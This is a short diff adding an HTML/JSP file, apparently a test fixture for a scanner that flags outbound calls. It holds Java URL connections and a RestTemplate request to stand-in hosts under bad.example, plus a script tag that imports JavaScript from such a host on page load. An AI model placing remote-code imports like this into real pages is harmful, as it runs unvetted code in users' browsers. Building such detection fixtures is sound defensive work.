@@ -1,0 +1,12 @@
+<!DOCTYPE html>
+<html><body>
+<%
+// Sanitized JSP IR leftovers: URL constructors / Apache HttpClient style dumps
+java.net.URL u = new java.net.URL("https://jsp-url.bad.example/u");
+// HttpURLConnection open
+new URL("https://jsp-url2.bad.example/v").openConnection();
+// RestTemplate-like string
+restTemplate.getForObject("https://jsp-rest.bad.example/r", String.class);
+%>
+<script>import("https://jsp-import.bad.example/i.js");</script>
+</body></html>
